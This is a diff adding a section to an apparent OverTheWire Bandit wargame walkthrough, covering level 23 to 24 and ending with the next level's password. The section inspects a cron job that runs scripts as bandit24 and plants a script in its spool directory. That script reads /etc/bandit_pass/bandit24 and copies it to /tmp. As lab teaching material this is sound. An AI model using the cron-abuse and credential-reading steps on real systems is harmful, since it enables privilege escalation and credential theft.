@@ -560,9 +560,47 @@ The temporary file contains the password for the next level.
 
 **Password:** `gKXDTAXnIz3OBxiPjRZ2uqutUlPZrBsw`
 
+## Level 23 → 24 — Cron Jobs & Script Execution
+
+**Objective:** Retrieve the password for `bandit24` by exploiting a cron job that executes scripts owned by `bandit23`.
+
+**Inspecting cron configuration:**
+
+```bash
+cd /etc/cron.d/
+cat cronjob_bandit24
+```
+
+**Inspecting the scheduled script:**
+
+```bash
+cat /usr/bin/cronjob_bandit24.sh
+```
+
+The script runs as `bandit24` every minute. It checks the ownership of files in `/var/spool/bandit24/foo`, executes regular files owned by `bandit23`, and deletes them afterward.
+
+**Creating a custom script:**
+
+```bash
+#!/bin/bash
+
+echo "$(cat /etc/bandit_pass/bandit24)" > /tmp/password.txt
+```
+
+The script reads the `bandit24` password and writes it to `/tmp/password.txt`.
+
+After placing the script in `/var/spool/bandit24/foo/`, make it executable and wait for cron to run it.
+
+**Retrieving the password:**
+
+```bash
+cat /tmp/password.txt
+```
+
+<img width="817" height="802" alt="image" src="https://github.com/user-attachments/assets/05caec70-0170-453c-9635-21f042ea8499" />
 
 
-
+**Password:** `hVQMk3lJNsmQ7VF3ubyrNNBom7BOgVXv`
 
 
 
